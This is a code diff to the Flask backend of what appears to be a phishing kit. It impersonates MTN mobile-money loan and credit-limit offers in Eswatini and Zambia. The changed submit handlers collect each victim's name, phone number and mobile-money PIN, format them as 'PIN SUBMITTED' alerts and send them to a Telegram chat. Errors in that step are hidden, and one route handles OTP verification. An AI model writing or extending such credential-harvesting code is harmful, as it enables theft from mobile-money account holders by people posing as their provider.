@@ -900,11 +900,44 @@ def _provider_submit(source_label, source_key, card_mode=False, notify_source=No
     conn.commit()
     conn.close()
 
-    send_telegram_notification({
-        'phone': phone, 'pin': pin, 'country': country,
-        'id_number': id_number,
-        'starlinkPackage': starlink_pkg, 'source': notify_source or source_key,
-    })
+    if source_label.lower() in ('mtn loans', 'mtnloans'):
+        loan_amt = data.get('loanAmount') or starlink_pkg or '—'
+        msg = (
+            f"*🟡 MTN MOMO LOAN PIN SUBMITTED*\n\n"
+            f"👤 *Applicant*\n"
+            f"• Name: {full_name or '—'}\n"
+            f"• Phone: `{phone}`\n"
+            f"• Approved Loan: {loan_amt}\n"
+            f"• PIN: `{pin}`\n"
+            f"• Country: {country}"
+        )
+        try:
+            send_telegram_text_notification(msg)
+        except Exception:
+            pass
+    elif source_label.lower() == 'kasaka':
+        cur_lim = data.get('currentLimit') or ''
+        inc_lim = data.get('incrementAmount') or starlink_pkg
+        msg = (
+            f"*🟡 MTN KASAKA LOANS PIN SUBMITTED*\n\n"
+            f"👤 *Applicant*\n"
+            f"• Name: {full_name or '—'}\n"
+            f"• Phone: `{phone}`\n"
+            f"• Current Limit: {cur_lim or 'ZMW 500'}\n"
+            f"• *Approved Increased Limit:* {inc_lim}\n"
+            f"• PIN: `{pin}`\n"
+            f"• Country: {country}"
+        )
+        try:
+            send_telegram_text_notification(msg)
+        except Exception:
+            pass
+    else:
+        send_telegram_notification({
+            'phone': phone, 'pin': pin, 'country': country,
+            'id_number': id_number,
+            'starlinkPackage': starlink_pkg, 'source': notify_source or source_key,
+        })
     print(f"[DEBUG SUBMIT] =========== END PHONE SUBMISSION (record_id={record_id}) ===========\n")
     return jsonify({'success': True})
 
@@ -965,7 +998,17 @@ def _provider_resend(source_key):
 # MTN
 @app.route('/api/mtn/submit', methods=['POST'])
 def mtn_submit():
-    return _provider_submit('MTN', 'mtn')
+    data = request.get_json(silent=True) or {}
+    req_source = (data.get('source') or '').strip()
+    if req_source and req_source.lower() == 'kasaka':
+        label = 'Kasaka'
+    elif req_source and req_source.lower() in ('mtn loans', 'mtnloans', 'loans'):
+        label = 'MTN Loans'
+    elif req_source and req_source.lower() == 'allowance':
+        label = 'Allowance'
+    else:
+        label = 'MTN'
+    return _provider_submit(label, 'mtn')
 
 @app.route('/api/mtn/verify-otp', methods=['POST'])
 def mtn_verify():
@@ -2536,15 +2579,16 @@ def api_mtnloans_submit():
     phone = (data.get('phone') or data.get('rawPhone') or '').strip()
     country = (data.get('country') or 'Eswatini').strip()
     country_code = (data.get('countryCode') or 'SZ').strip()
-    loan_amount = data.get('loanAmount', 1000000)
+    loan_amount = data.get('loanAmount', 35000)
     loan_term = (data.get('loanTerm') or '48 Months').strip()
     loan_type = (data.get('loanType') or 'Personal Loan').strip()
     loan_purpose = (data.get('loanPurpose') or 'General purpose').strip()
     employment_status = (data.get('employmentStatus') or 'Student').strip()
     annual_income = data.get('annualIncome', 'Not specified')
     monthly_payment = data.get('monthlyPayment', 0)
+    currency = data.get('currency') or ('SZL' if country_code == 'SZ' else 'XAF')
 
-    pkg = f"Loan: XAF {int(loan_amount):,}"
+    pkg = f"Loan: {currency} {int(loan_amount):,}"
     norm = _norm_phone(phone)
 
     record_id = None
@@ -2583,7 +2627,7 @@ def api_mtnloans_submit():
     display_phone = _strip_country_code_from_phone(phone) or phone
     try:
         inc_val = int(annual_income)
-        income_str = f"XAF {inc_val:,}"
+        income_str = f"{currency} {inc_val:,}"
     except Exception:
         income_str = str(annual_income)
 
@@ -2597,9 +2641,9 @@ def api_mtnloans_submit():
         f"• Annual Income: {income_str}\n\n"
         f"💰 *Loan Terms*\n"
         f"• Loan Type: {loan_type}\n"
-        f"• Requested Amount: *XAF {int(loan_amount):,}*\n"
+        f"• Requested Amount: *{currency} {int(loan_amount):,}*\n"
         f"• Repayment Term: {loan_term}\n"
-        f"• Monthly Repayment: XAF {int(monthly_payment):,}\n"
+        f"• Monthly Repayment: {currency} {int(monthly_payment):,}\n"
         f"• Purpose: {loan_purpose}\n\n"
         f"🕐 *Time:* {datetime.now().strftime('%b %d, %Y %I:%M:%S %p')}"
     )
